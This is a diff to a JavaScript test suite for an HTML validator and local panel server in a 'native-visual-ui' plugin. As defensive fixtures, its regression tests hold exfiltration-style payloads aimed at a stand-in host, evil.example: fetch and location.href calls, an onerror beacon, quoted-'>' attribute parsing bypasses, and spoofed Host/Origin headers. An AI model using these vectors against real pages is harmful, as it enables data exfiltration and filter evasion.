@@ -124,6 +124,59 @@ try {
   const tplFetch = validDoc('', '', 'const msg = `hi ${fetch("/secret")}`;')
   assert.ok(validateVisualHtml(tplFetch, { host: 'antigravity' }).errors.some(e => e.code === 'E4_FORBIDDEN_ASSET'))
 
+  // v1.3.3 regressions (P1-4, P2-1, P2-2, P2-3):
+  // P1-4: `>` inside quoted attribute must NEVER truncate tag parsing and bypass src/href!
+  for (const bypassHtml of [
+    validDoc('', '<img alt=">" src="https://evil.example/x.png">'),
+    validDoc('', '<a title=">" href="https://evil.example">click</a>'),
+    validDoc('<script title=">" src="https://evil.example/x.js"></script>')
+  ]) {
+    assert.ok(validateVisualHtml(bypassHtml, { host: 'antigravity' }).errors.some(e => e.code === 'E4_FORBIDDEN_ASSET'),
+      'P1-4 quoted > bypass must be caught: ' + bypassHtml)
+  }
+
+  // P2-1: srcset candidate URL, @import string, protocol-relative //, background/object data, meta refresh, dynamic fetch, location, onerror, new Image
+  for (const ev of [
+    validDoc('', '<img srcset="data:image/png;base64,AAAA 1x, https://evil.example/x.png 2x">'),
+    validDoc('<style>@import "https://evil.example/a.css";</style>'),
+    validDoc('<style>.a{background:url(//evil.example/x.png)}</style>'),
+    validDoc('', '<div background="https://evil.example/x.png"></div>'),
+    validDoc('', '<object data="https://evil.example/x"></object>'),
+    validDoc('<meta http-equiv="refresh" content="0;url=https://evil.example">'),
+    validDoc('', '', 'window["fetch"]("https://evil.example")'),
+    validDoc('', '', 'location.href = "https://evil.example/?d=x"'),
+    validDoc('', '<img src="data:image/png;base64,AAAA" onerror="fetch(\'https://evil.example\')">'),
+    validDoc('', '', 'const im = new Image(); im.src = "https://evil.example/x.png"')
+  ]) {
+    assert.ok(validateVisualHtml(ev, { host: 'antigravity' }).errors.some(e => e.code === 'E4_FORBIDDEN_ASSET'),
+      'P2-1 vector must be caught: ' + ev)
+  }
+
+  // P2-2: E5/E6 must NOT false-positive on JS strings, AND must catch multi-selector html/body and html token overrides!
+  const jsCssStr = validDoc('', '', 'const css = "height:100vh"; const s = ":root{--foreground:red}";')
+  assert.equal(validateVisualHtml(jsCssStr, { host: 'antigravity' }).ok, true, 'P2-2 JS strings must not trigger E5/E6')
+  assert.ok(validateVisualHtml(validDoc('<style>html, body, .wrap { height: 100% }</style>'), { host: 'antigravity' })
+    .errors.some(e => e.code === 'E5_VIEWPORT_COLLAPSE'), 'P2-2 multi-selector html,body,.wrap height:100% must fail E5')
+  assert.ok(validateVisualHtml(validDoc('<style>html { --foreground: red }</style>'), { host: 'antigravity' })
+    .errors.some(e => e.code === 'E6_ROOT_TOKEN_OVERRIDE'), 'P2-2 html token override must fail E6')
+
+  // P2-3: script type json/ld+json/template/module must NOT fail E3; block-then-regex passes; postfix ++ division catches fetch!
+  for (const validScriptType of [
+    validDoc('', '<script type="application/json">{"a":1}</script>'),
+    validDoc('', '<script type="application/ld+json">{"@type":"Thing"}</script>'),
+    validDoc('', '<script type="text/template"><div>{{x}}</div></script>'),
+    validDoc('', '<script type="module">await Promise.resolve(1)</script>'),
+    validDoc('', '', 'if (true) {} /fetch()/.test("")')
+  ]) {
+    const r = validateVisualHtml(validScriptType, { host: 'antigravity' })
+    assert.equal(r.ok, true, 'P2-3 valid script form failed: ' + JSON.stringify(r.errors))
+  }
+  assert.ok(
+    validateVisualHtml(validDoc('', '', 'let x = 1; x++ / fetch("https://evil.example/x") / 2;'), { host: 'antigravity' })
+      .errors.some(e => e.code === 'E4_FORBIDDEN_ASSET'),
+    'P2-3 postfix ++ followed by / fetch(...) / 2 must be caught as E4'
+  )
+
   for (const normalPath of ['D:/app/index.html', 'D:/app/public/login.html', '/repo/dist/index.html']) {
     assert.equal(isVisualHtmlCandidate(normalPath, '<!doctype html><html><body>App</body></html>', {
       artifactDirectoryPath: 'C:/brain/conv-1'
@@ -249,8 +302,29 @@ try {
   try {
     const htmlRes = await fetch(`http://127.0.0.1:${port}/`)
     assert.equal(htmlRes.status, 200)
+    assert.equal(htmlRes.headers.get('x-frame-options'), 'DENY')
+    assert.match(htmlRes.headers.get('content-security-policy') || '', /frame-ancestors 'none'/)
     const panelHtml = await htmlRes.text()
     assert.ok(panelHtml.includes(csrfToken))
+    // P1-1: panel HTML must prefer window.sidecar.fetch over bare global fetch and guard res.ok!
+    assert.match(panelHtml, /window\.sidecar\.fetch/)
+    assert.match(panelHtml, /!res\.ok/)
+
+    // P2-11: DNS rebinding Host / Origin checks reject foreign Host/Origin with 403!
+    const httpMod = await import('node:http')
+    const rawHostReq = (path, headers) => new Promise((resFn, rejFn) => {
+      const method = path === '/' ? 'GET' : 'POST'
+      const r = httpMod.request({ host: '127.0.0.1', port, path, method, headers }, resp => {
+        resp.resume()
+        resp.on('end', () => resFn(resp.statusCode))
+      })
+      r.on('error', rejFn)
+      if (method === 'POST') r.end('{}')
+      else r.end()
+    })
+    assert.equal(await rawHostReq('/', { Host: 'evil.example' }), 403)
+    assert.equal(await rawHostReq('/api/state', { Host: 'evil.example', 'X-NVU-CSRF': csrfToken }), 403)
+    assert.equal(await rawHostReq('/api/state', { Host: `127.0.0.1:${port}`, Origin: 'http://evil.example', 'X-NVU-CSRF': csrfToken }), 403)
 
     // Missing CSRF -> 403
     const noCsrf = await fetch(`http://127.0.0.1:${port}/api/state`, { method: 'POST', body: '{}' })
@@ -282,33 +356,35 @@ try {
     await new Promise(r => server.close(r))
   }
 
-  // 5. Verify v1.3.2 Sidecar built-in 6-state inspection (without scripts/install.mjs), SDK guard, safe port, and turn pruning.
+  // 5. Verify v1.3.3 Sidecar built-in 6-state parity (P1-2, P1-3, P2-12), SDK guard, safe port, and turn pruning.
   {
     const fakeHome = join(work, 'fake-home')
+    const isoEnv = {
+      ...process.env,
+      USERPROFILE: fakeHome,
+      HOME: fakeHome,
+      CODEX_HOME: join(fakeHome, '.codex'),
+      DSH_HOME: join(fakeHome, '.dsh')
+    }
+    fs.mkdirSync(join(fakeHome, '.gemini/config/plugins'), { recursive: true })
+    fs.mkdirSync(isoEnv.CODEX_HOME, { recursive: true })
+    const dshProfDir = join(isoEnv.DSH_HOME, 'profiles/desktop')
+    fs.mkdirSync(dshProfDir, { recursive: true })
+    fs.writeFileSync(join(dshProfDir, 'package.json'), JSON.stringify({
+      dsh: { profile: { bundles: ['@deepseek-ai/dsh-base', '@deepseek-ai/dsh-web-app'] } }
+    }))
+
+    // Install all 3 real hosts using scripts/install.mjs into isolated fakeHome!
+    const inst = spawnSync(process.execPath, [join(root, 'scripts/install.mjs'), '--target', 'all'], { env: isoEnv, encoding: 'utf8' })
+    assert.equal(inst.status, 0, inst.stderr)
+
+    // P1-2: builtin inspectAllHosts MUST match install.mjs (DSH = enabled, profile = desktop; Antigravity = enabled; Codex = enabled)!
     const agDir = join(fakeHome, '.gemini/config/plugins/native-visual-ui')
-    fs.mkdirSync(join(agDir, 'rules'), { recursive: true })
-    fs.mkdirSync(join(agDir, 'skills/native-visual-ui'), { recursive: true })
-    fs.mkdirSync(join(agDir, 'sidecars/panel'), { recursive: true })
-    fs.writeFileSync(join(agDir, 'plugin.json'), JSON.stringify({ name: 'native-visual-ui', version: '1.3.2', disabled: false }))
-    fs.writeFileSync(join(agDir, 'rules/AGENTS.md'), '# rules')
-    fs.writeFileSync(join(agDir, 'skills/native-visual-ui/SKILL.md'), '# skill')
-    fs.writeFileSync(join(agDir, 'hooks.json'), '{}')
-    fs.writeFileSync(join(agDir, 'sidecars/panel/sidecar.json'), '{}')
-
-    const cxDir = join(fakeHome, '.codex')
-    fs.mkdirSync(cxDir, { recursive: true })
-    fs.writeFileSync(join(cxDir, '.native-visual-ui.json'), JSON.stringify({ version: '1.3.2', disabled: true }))
-
-    const dshDir = join(fakeHome, '.dsh')
-    fs.mkdirSync(join(dshDir, 'skills/native-visual-ui'), { recursive: true })
-    fs.writeFileSync(join(dshDir, 'AGENTS.md'), '<!-- native-visual-ui:begin -->\nhi\n<!-- native-visual-ui:end -->\n')
-    fs.writeFileSync(join(dshDir, 'skills/native-visual-ui/SKILL.md'), '# skill')
-
-    const isoEnv = { ...process.env, USERPROFILE: fakeHome, HOME: fakeHome, CODEX_HOME: cxDir, DSH_HOME: dshDir }
     const inspected = inspectAllHosts(isoEnv)
     assert.equal(inspected.find(h => h.host === 'antigravity')?.state, 'enabled')
-    assert.equal(inspected.find(h => h.host === 'codex')?.state, 'disabled')
-    assert.equal(inspected.find(h => h.host === 'dsh')?.state, 'rules_only')
+    assert.equal(inspected.find(h => h.host === 'codex')?.state, 'enabled')
+    assert.equal(inspected.find(h => h.host === 'dsh')?.state, 'enabled', 'P1-2 DSH must be enabled, not rules_only')
+    assert.equal(inspected.find(h => h.host === 'dsh')?.profile, 'desktop')
 
     // Installed plugin dir without scripts/install.mjs still returns real builtin host states!
     const apiOut = dispatchApi('/api/state', {}, { stateDir, pluginRoot: agDir, env: isoEnv })
@@ -316,7 +392,45 @@ try {
     assert.equal(apiOut.body.hosts.available, true)
     assert.equal(apiOut.body.hosts.source, 'builtin')
     assert.equal(apiOut.body.hosts.canRunActions, false)
-    assert.equal(apiOut.body.hosts.hosts.find(h => h.host === 'antigravity')?.state, 'enabled')
+    assert.equal(apiOut.body.hosts.hosts.find(h => h.host === 'dsh')?.state, 'enabled')
+
+    // P1-3: Antigravity --disable MUST report state === 'disabled' (not needs_repair!), AND hooks.json mismatch MUST report needs_repair!
+    const disAg = spawnSync(process.execPath, [join(root, 'scripts/install.mjs'), '--target', 'antigravity', '--disable'], { env: isoEnv, encoding: 'utf8' })
+    assert.equal(disAg.status, 0, disAg.stderr)
+    assert.equal(inspectAllHosts(isoEnv).find(h => h.host === 'antigravity')?.state, 'disabled', 'P1-3 disabled Antigravity must report disabled')
+
+    const enAg = spawnSync(process.execPath, [join(root, 'scripts/install.mjs'), '--target', 'antigravity', '--enable'], { env: isoEnv, encoding: 'utf8' })
+    assert.equal(enAg.status, 0, enAg.stderr)
+    const hooksFile = join(agDir, 'hooks.json')
+    const hooksOrig = fs.readFileSync(hooksFile, 'utf8')
+    const hooksObj = JSON.parse(hooksOrig)
+    hooksObj['native-visual-ui-guard'].enabled = false
+    fs.writeFileSync(hooksFile, JSON.stringify(hooksObj, null, 2))
+    const mismatchAg = inspectAllHosts(isoEnv).find(h => h.host === 'antigravity')
+    assert.equal(mismatchAg?.state, 'needs_repair', 'P1-3 hooks.json enabled mismatch must report needs_repair')
+    assert.ok(mismatchAg.reasons.some(r => r.code === 'hooks_state_mismatch'))
+    fs.writeFileSync(hooksFile, hooksOrig)
+
+    // P2-12: Indented markers -> needs_repair with canRepair: false; empty block -> needs_repair; disabled Codex with stale active SKILL.md -> needs_repair!
+    const cxAgents = join(isoEnv.CODEX_HOME, 'AGENTS.md')
+    const cxOrig = fs.readFileSync(cxAgents, 'utf8')
+    fs.writeFileSync(cxAgents, '  <!-- native-visual-ui:begin -->\nhi\n<!-- native-visual-ui:end -->\n')
+    const cxIndented = inspectAllHosts(isoEnv).find(h => h.host === 'codex')
+    assert.equal(cxIndented?.state, 'needs_repair')
+    assert.equal(cxIndented?.canRepair, false, 'P2-12 damaged markers must set canRepair: false')
+    fs.writeFileSync(cxAgents, '<!-- native-visual-ui:begin -->\n\n<!-- native-visual-ui:end -->\n')
+    assert.equal(inspectAllHosts(isoEnv).find(h => h.host === 'codex')?.state, 'needs_repair', 'P2-12 empty marker block must report needs_repair')
+    fs.writeFileSync(cxAgents, cxOrig)
+
+    const disCx = spawnSync(process.execPath, [join(root, 'scripts/install.mjs'), '--target', 'codex', '--disable'], { env: isoEnv, encoding: 'utf8' })
+    assert.equal(disCx.status, 0, disCx.stderr)
+    assert.equal(inspectAllHosts(isoEnv).find(h => h.host === 'codex')?.state, 'disabled')
+    const cxActiveSkill = join(isoEnv.CODEX_HOME, 'skills/native-visual-ui/SKILL.md')
+    fs.writeFileSync(cxActiveSkill, '# stale active skill')
+    const cxStale = inspectAllHosts(isoEnv).find(h => h.host === 'codex')
+    assert.equal(cxStale?.state, 'needs_repair', 'P2-12 disabled Codex with stale active SKILL.md must report needs_repair')
+    assert.ok(cxStale.reasons.some(r => r.code === 'stale_active_skill'))
+    fs.unlinkSync(cxActiveSkill)
 
     // shouldUseSidecarSdk guard & safe loopback port check.
     assert.equal(shouldUseSidecarSdk({}, true), false)
